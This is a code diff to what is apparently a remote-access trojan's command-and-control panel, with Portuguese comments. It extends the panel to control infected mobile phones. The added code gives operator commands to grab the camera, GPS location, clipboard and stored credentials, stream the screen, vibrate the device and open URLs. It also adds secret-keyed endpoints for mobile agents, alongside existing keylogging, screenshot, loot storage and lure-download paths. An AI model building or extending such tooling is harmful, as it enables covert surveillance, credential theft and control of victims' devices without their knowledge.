@@ -35,6 +35,7 @@ HERE = os.path.dirname(os.path.abspath(__file__))
 sys.path.insert(0, HERE)
 
 import server as S
+import mobile
 
 LOOT = os.path.join(HERE, "loot")
 
@@ -547,6 +548,15 @@ function runLine() {
   if (v === 'info') return exec('sysinfo', {}, txt);
   if (v === 'ps') return exec('ps', {}, txt);
   if (v === 'screenshot') return exec('screenshot', {}, txt);
+  if (v === 'cam') return exec('cam', {}, txt);
+  if (v === 'gps') return exec('gps', {}, txt);
+  if (v === 'clip') return exec('clip', {}, txt);
+  if (v === 'cred' || v === 'creds') return exec('creds', {}, txt);
+  if (v === 'vibrate') return exec('vibrate', {ms: parseInt(rest[0]) || 800}, txt);
+  if (v === 'torch') return exec('torch', {state: rest[0] || 'on'}, txt);
+  if (v === 'wake') return exec('wake', {}, txt);
+  if (v === 'open') return exec('open', {url: rest.join(' ')}, txt);
+  if (v === 'screen') return exec('frame', {}, txt);
   if (v === 'keylog') return exec('keylog', {action: rest[0] || 'dump'}, txt);
   if (v === 'placa') return exec('placa', rest[0] === 'off' ? {action:'off'} : {text: rest.join(' ')}, txt);
   if (v === 'msg') return exec('msg', {text: rest.join(' ')}, txt);
@@ -619,12 +629,13 @@ class App:
         self.c2 = S.Server(c2_host, c2_port, key)
         self.c2_port = c2_port
         self.http = HttpRegistry(key)
+        self.mobile = mobile.Registry()
         self.agent = None
         os.makedirs(LOOT, exist_ok=True)
 
     def sessions(self):
         out = []
-        for s in self.c2.all() + self.http.all():
+        for s in self.c2.all() + self.http.all() + self.mobile.all():
             i = s.info or {}
             if isinstance(s.addr, tuple):
                 addr = "%s:%d" % (s.addr[0], s.addr[1])
@@ -653,10 +664,10 @@ class App:
         return self.agent.pid
 
     def execute(self, sid, op, args):
-        sess = self.c2.get(sid) or self.http.get(sid)
+        sess = self.c2.get(sid) or self.http.get(sid) or self.mobile.get(sid)
         if not sess or not sess.alive:
             return {"ok": False, "out": "session unavailable"}
-        if getattr(sess, "transport", "") == "http":
+        if getattr(sess, "transport", "") in ("http", "celular"):
             # o agente faz long-poll de 20s: mais de 25s sem contato = sumiu.
             # Sem isso o painel enfileirava o comando e travava 5 min a toa.
             age = time.time() - getattr(sess, "last_seen", 0)
@@ -761,7 +772,8 @@ class Handler(BaseHTTPRequestHandler):
         self._send(code, json.dumps(obj))
 
     def _frame(self, sid, width=1280, quality=55):
-        sess = (self.app.c2.get(sid) or self.app.http.get(sid)) if sid else None
+        sess = (self.app.c2.get(sid) or self.app.http.get(sid)
+                or self.app.mobile.get(sid)) if sid else None
         if not sess or not sess.alive:
             return self._json({"ok": False, "out": "session unavailable"}, 404)
         try:
@@ -813,6 +825,12 @@ class Handler(BaseHTTPRequestHandler):
 
     def do_GET(self):
         path = urlparse(self.path).path
+        if path in ("/m", "/v"):
+            q = parse_qs(urlparse(self.path).query)
+            k = (q.get("k", [None])[0] or "")
+            if k != mobile.SECRET and not self._authed():
+                return self._send(404, "Not Found", "text/plain; charset=utf-8")
+            return self._send(200, mobile.page_html(), "text/html; charset=utf-8")
         if path in ("/i", "/download", "/s.ps1", "/1") or path.startswith("/d/"):
             return self._lure()
         if path == "/":
@@ -873,6 +891,22 @@ class Handler(BaseHTTPRequestHandler):
 
         if path in ("/c2/poll", "/c2/result"):
             return self._c2(path, raw)
+
+        if path.startswith("/m/"):
+            try:
+                mbody = json.loads(raw or b"{}")
+            except Exception:
+                mbody = {}
+            if not isinstance(mbody, dict) or str(mbody.get("k") or "") != mobile.SECRET:
+                return self._json({"ok": False, "out": "bad key"}, 403)
+            addr = (self.headers.get("CF-Connecting-IP")
+                    or self.headers.get("X-Forwarded-For")
+                    or self.client_address[0])
+            try:
+                code, obj = mobile.api(self.app, path, mbody, addr)
+            except Exception as exc:
+                code, obj = 500, {"ok": False, "out": "erro %s" % exc}
+            return self._json(obj, code)
 
         if not self._authed():
             return self._send(404, "Not Found", "text/plain; charset=utf-8")
